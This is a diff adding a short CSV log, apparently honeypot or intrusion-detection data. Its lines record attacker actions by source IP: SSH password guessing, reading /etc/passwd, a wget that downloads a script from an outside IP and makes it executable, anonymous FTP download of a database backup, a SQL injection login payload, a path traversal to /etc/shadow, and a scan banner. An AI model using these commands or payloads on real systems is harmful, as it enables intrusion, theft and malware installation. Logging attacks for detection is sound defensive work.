@@ -1,0 +1,14 @@
+192.168.45.10,SSH,login root:123456
+192.168.45.10,SSH,login admin:admin123
+192.168.45.10,SSH,uname -a
+192.168.45.10,SSH,cat /etc/passwd
+192.168.45.10,SSH,wget http://185.220.101.4/drop.sh && chmod +x drop.sh
+10.10.14.88,FTP,USER anonymous
+10.10.14.88,FTP,PASS guest@example.com
+10.10.14.88,FTP,LIST
+10.10.14.88,FTP,RETR backup_db.sql.gz
+172.16.8.19,WEB,GET /admin-login
+172.16.8.19,WEB,POST /login?user=admin&pass=' OR '1'='1
+172.16.8.19,WEB,GET /../../etc/shadow
+203.0.113.5,SSH,SSH-2.0-Nmap-NSE-Banner-Scan
+203.0.113.5,WEB,HEAD /robots.txt
